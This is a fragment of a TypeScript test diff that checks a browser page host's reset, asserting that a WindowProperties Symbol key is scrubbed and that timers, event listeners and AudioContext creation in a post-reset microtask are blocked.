+    await new Promise((r) => setTimeout(r, 50));
+    const postCheck = await host.page.evaluate(() => {
+      const wp = Object.getPrototypeOf(Window.prototype);
+      const sym = Symbol.for("omnisynthPass58WpTest");
+      return {
+        wpScrubbed: !Object.prototype.hasOwnProperty.call(wp, sym),
+        timerFired: Boolean((globalThis as Record<string, unknown>).__postResetTimerFired),
+        probe: (globalThis as Record<string, unknown>).__postResetProbe ?? null,
+      };
+    });
+    assert.equal(postCheck.wpScrubbed, true, "WindowProperties Symbol key must be scrubbed on reset");
+    assert.equal(postCheck.timerFired, false, "post-reset microtask must not schedule a firing setTimeout");
+    if (postCheck.probe && typeof postCheck.probe === "object") {
+      const p = postCheck.probe as { timer?: string; listener?: string; ctx?: string };
+      assert.equal(p.timer, "blocked", "post-reset microtask setTimeout must be blocked");
+      assert.equal(p.listener, "blocked", "post-reset microtask addEventListener must be blocked");
+      assert.equal(p.ctx, "blocked", "post-reset microtask new AudioContext() must be blocked");
+    }
+  } finally {
+    await host.close();
   }
 });
